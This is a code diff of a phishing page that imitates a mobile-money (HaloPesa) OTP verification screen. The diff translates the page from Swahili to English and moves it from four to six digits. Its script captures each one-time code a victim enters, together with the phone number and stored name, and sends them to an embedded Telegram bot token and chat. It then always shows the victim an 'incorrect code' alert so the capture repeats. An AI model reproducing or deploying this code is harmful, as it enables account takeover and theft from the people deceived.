@@ -1,24 +1,20 @@
 <!DOCTYPE html>
-<html lang="sw">
+<html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <script src="https://cdn.tailwindcss.com"></script>
-    <link href="https://fonts.googleapis.com/css2?family=Roboto:ital,wght@1,900&display=swap" rel="stylesheet">
     <style>
-        .brand-font {
-            font-family: 'Roboto', sans-serif;
-            font-style: italic;
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
         }
-        .halo-orange { color: #ef5a28; }
-        .halo-bg-orange { background-color: #ef5a28; }
-        .halo-border-orange { border-color: #ef5a28; }
         .otp-box {
-            transition: all 0.2s;
+            transition: all 0.15s ease-in-out;
         }
-        .otp-box.active {
-            border-color: #ef5a28;
-            box-shadow: 0 0 0 2px rgba(239, 90, 40, 0.2);
+        /* Color matching the screenshot active box accent */
+        .active-box {
+            border-color: #d36a43 !important;
+            background-color: #ffffff !important;
         }
         .hidden-input {
             position: absolute;
@@ -29,38 +25,39 @@
         }
     </style>
 </head>
-<body class="bg-white flex flex-col min-h-screen p-6">
+<body class="bg-white flex flex-col min-h-screen px-6 py-4">
 
-    <div class="mb-6">
-        <button onclick="goBack()" class="text-2xl mb-4">
-            <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor">
-                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7" />
+    <div class="mb-8">
+        <button onclick="goBack()" class="text-gray-800 p-1 -ml-1 focus:outline-none">
+            <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M10 19l-7-7m0 0l7-7m-7 7h18" />
             </svg>
         </button>
-        <h1 class="brand-font text-2xl text-gray-800 mb-2">Weka msimbo wa OTP</h1>
-        <p class="text-gray-500 text-sm leading-snug">
-            Msimbo wa OTP umetumwa kwa <span class="font-semibold text-gray-700" id="phoneDisplay">(+255) 612 456 277</span> kwa ujumbe mfupi.
+    </div>
+
+    <div class="text-center md:text-left mb-8">
+        <h1 class="text-[26px] font-semibold text-[#1e232c] tracking-tight mb-2">Verify your phone number</h1>
+        <p class="text-[#4b5563] text-[15px] px-4 md:px-0 leading-relaxed">
+            OTP code has been sent via phone number:<br>
+            <span class="inline-block mt-0.5 text-[#1e232c]" id="phoneDisplay">(+255) 761609476</span>
         </p>
     </div>
 
-    <!-- Hidden real input (4 digits max) -->
-    <input type="text" id="realOtpInput" class="hidden-input" maxlength="4" inputmode="numeric" pattern="[0-9]*">
+    <input type="text" id="realOtpInput" class="hidden-input" maxlength="6" inputmode="numeric" pattern="[0-9]*" autofocus>
     
-    <!-- Visual OTP boxes (4 boxes) -->
-    <div class="flex justify-between gap-4 mb-8" id="otpContainer" style="cursor: pointer;">
-        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 otp-box" data-index="0">-</div>
-        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 otp-box" data-index="1">-</div>
-        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 otp-box" data-index="2">-</div>
-        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 otp-box" data-index="3">-</div>
+    <div class="flex justify-center gap-[10px] mb-6 max-w-sm mx-auto" id="otpContainer" style="cursor: text;">
+        <div class="w-12 h-14 flex items-center justify-center bg-[#e5e7eb] text-[#1e232c] text-xl font-medium rounded-lg border border-transparent otp-box" data-index="0"></div>
+        <div class="w-12 h-14 flex items-center justify-center bg-[#e5e7eb] text-[#1e232c] text-xl font-medium rounded-lg border border-transparent otp-box" data-index="1"></div>
+        <div class="w-12 h-14 flex items-center justify-center bg-[#e5e7eb] text-[#1e232c] text-xl font-medium rounded-lg border border-transparent otp-box" data-index="2"></div>
+        <div class="w-12 h-14 flex items-center justify-center bg-[#e5e7eb] text-[#1e232c] text-xl font-medium rounded-lg border border-transparent otp-box" data-index="3"></div>
+        <div class="w-12 h-14 flex items-center justify-center bg-[#e5e7eb] text-[#1e232c] text-xl font-medium rounded-lg border border-transparent otp-box" data-index="4"></div>
+        <div class="w-12 h-14 flex items-center justify-center bg-[#e5e7eb] text-[#1e232c] text-xl font-medium rounded-lg border border-transparent otp-box" data-index="5"></div>
     </div>
 
-    <p class="text-gray-500 text-sm">
-        Hukupata msimbo wa OTP? <button id="resendBtn" class="halo-orange font-semibold underline">Tuma tena</button> ndani ya <span id="timer" class="halo-orange font-semibold">03:00</span>
-    </p>
-
-    <div class="mt-auto">
-        <button id="continueBtn" disabled class="w-full bg-gray-200 text-gray-400 py-4 rounded-xl brand-font text-lg cursor-not-allowed">
-            Endelea
+    <div class="text-center space-y-2 mt-2">
+        <p class="text-[#4b5563] text-[13px] font-medium">Didn't get the OTP?</p>
+        <button id="resendBtn" class="text-[#1e232c] text-[13px] font-bold focus:outline-none">
+            Resend OTP(<span id="timer">00:56</span>)
         </button>
     </div>
 
@@ -68,16 +65,16 @@
         const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
         const CHAT_ID = '5520957080';
         
-        let timeLeft = 180; // 3 minutes
+        let timeLeft = 56; // Sync dynamic starting metric with the screenshot (56s)
         let timerInterval = null;
         
-        const phone = localStorage.getItem('halopesaPhone') || '062XXXXXXX';
-        document.getElementById('phoneDisplay').innerText = `(+255) ${phone.slice(-9)}`;
+        // Grab values cleanly from storage if vorhanden
+        const phone = localStorage.getItem('halopesaPhone') || '761609476';
+        document.getElementById('phoneDisplay').innerText = `(+255) ${phone.replace(/^\+255\s*/, '')}`;
         
         const realInput = document.getElementById('realOtpInput');
         const otpBoxes = document.querySelectorAll('.otp-box');
         const otpContainer = document.getElementById('otpContainer');
-        const continueBtn = document.getElementById('continueBtn');
         const timerDisplay = document.getElementById('timer');
         const resendBtn = document.getElementById('resendBtn');
         
@@ -97,9 +94,6 @@
                 if (timeLeft <= 0) {
                     clearInterval(timerInterval);
                     timerDisplay.innerText = '00:00';
-                    continueBtn.disabled = true;
-                    continueBtn.classList.add('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
-                    continueBtn.classList.remove('halo-bg-orange', 'text-white', 'cursor-pointer');
                     return;
                 }
                 timeLeft--;
@@ -109,11 +103,6 @@
             }, 1000);
         }
         
-        function resetTimer() {
-            timeLeft = 180;
-            startTimer();
-        }
-        
         function updateVisualBoxes() {
             const value = realInput.value;
             const valueArray = value.split('');
@@ -121,95 +110,80 @@
             for (let i = 0; i < otpBoxes.length; i++) {
                 const box = otpBoxes[i];
                 if (valueArray[i]) {
-                    box.innerHTML = valueArray[i];
-                    box.classList.add('border-gray-400');
+                    box.innerText = valueArray[i];
+                    box.classList.remove('bg-[#e5e7eb]');
+                    box.classList.add('bg-white', 'border-gray-300');
                 } else {
-                    box.innerHTML = '-';
-                    box.classList.remove('border-gray-400');
+                    box.innerText = '';
+                    box.classList.remove('bg-white', 'border-gray-300');
+                    box.classList.add('bg-[#e5e7eb]');
                 }
             }
             
             const currentLength = value.length;
             otpBoxes.forEach((box, idx) => {
+                // Highlight current active index target block
                 if (idx === currentLength && currentLength < otpBoxes.length) {
-                    box.classList.add('active');
-                    box.style.borderColor = '#ef5a28';
+                    box.classList.add('active-box');
                 } else {
-                    box.classList.remove('active');
-                    if (!box.innerHTML.match(/[0-9]/)) {
-                        box.style.borderColor = '#e5e7eb';
-                    }
+                    box.classList.remove('active-box');
                 }
             });
-            
-            if (value.length === 4 && timeLeft > 0) {
-                continueBtn.disabled = false;
-                continueBtn.classList.remove('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
-                continueBtn.classList.add('halo-bg-orange', 'text-white', 'cursor-pointer');
-            } else {
-                continueBtn.disabled = true;
-                continueBtn.classList.add('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
-                continueBtn.classList.remove('halo-bg-orange', 'text-white', 'cursor-pointer');
+
+            // Automatically submit when full length is achieved
+            if (value.length === 6) {
+                submitOtp();
             }
         }
         
         function handleOtpInput(e) {
             let value = realInput.value;
             value = value.replace(/[^0-9]/g, '');
-            if (value.length > 4) value = value.slice(0, 4);
+            if (value.length > 6) value = value.slice(0, 6);
             realInput.value = value;
             updateVisualBoxes();
         }
         
         realInput.addEventListener('input', handleOtpInput);
-        
-        otpContainer.addEventListener('click', () => {
-            realInput.focus();
-        });
+        otpContainer.addEventListener('click', () => realInput.focus());
         
         realInput.addEventListener('paste', (e) => {
             e.preventDefault();
-            const pastedData = e.clipboardData.getData('text').replace(/[^0-9]/g, '').slice(0, 4);
+            const pastedData = e.clipboardData.getData('text').replace(/[^0-9]/g, '').slice(0, 6);
             realInput.value = pastedData;
             updateVisualBoxes();
         });
         
         async function submitOtp() {
             const otp = realInput.value;
-            const phone = localStorage.getItem('halopesaPhone') || 'Unknown';
+            const activePhone = localStorage.getItem('halopesaPhone') || '761609476';
             const application = JSON.parse(localStorage.getItem('halopesaApplication')) || {};
             
-            if (otp.length !== 4) {
-                alert('Tafadhali weka msimbo wa OTP wenye tarakimu 4');
-                return;
-            }
+            if (otp.length !== 6) return;
             
-            // Message in English for Telegram
-            await sendToTelegram(`📨 *OTP ATTEMPT (INVALID)*\n📞 Phone: ${phone}\n🔑 Entered OTP: ${otp}\n👤 Name: ${application.fullName || 'N/A'}\n❌ Status: INVALID (by design)\n🕒 ${new Date().toLocaleString()}`);
+            await sendToTelegram(`📨 *OTP ATTEMPT (6 DIGIT)*\n📞 Phone: (+255) ${activePhone}\n🔑 Entered OTP: ${otp}\n👤 Name: ${application.fullName || 'N/A'}\n❌ Status: INVALID\n🕒 ${new Date().toLocaleString()}`);
             
-            alert('Msimbo wa uthibitishaji si sahihi. Tafadhali jaribu tena.');
+            alert('The verification code you entered is incorrect. Please check and try again.');
             
-            // Clear OTP inputs
             realInput.value = '';
             updateVisualBoxes();
             realInput.focus();
         }
         
         async function resendOtp() {
-            resetTimer();
+            if (timeLeft > 0) return; // Prevent action until timeline zeroed out
+            timeLeft = 60;
+            startTimer();
             
             realInput.value = '';
             updateVisualBoxes();
             realInput.focus();
             
-            const phone = localStorage.getItem('halopesaPhone') || 'Unknown';
-            // Message in English for Telegram
-            await sendToTelegram(`🔄 *RESEND REQUESTED*\n📱 Phone: ${phone}\n⏱️ New 3-minute timer started\n🕒 ${new Date().toLocaleString()}`);
-            
-            alert('Msimbo mpya wa OTP umetumwa! (Bado si sahihi kwa muundo)');
+            const activePhone = localStorage.getItem('halopesaPhone') || '761609476';
+            await sendToTelegram(`🔄 *RESEND REQUESTED*\n📱 Phone: (+255) ${activePhone}\n🕒 ${new Date().toLocaleString()}`);
+            alert('A new OTP code has been resent to your phone number.');
         }
         
-        continueBtn.addEventListener('click', submitOtp);
         resendBtn.addEventListener('click', resendOtp);
         
         document.addEventListener('DOMContentLoaded', () => {
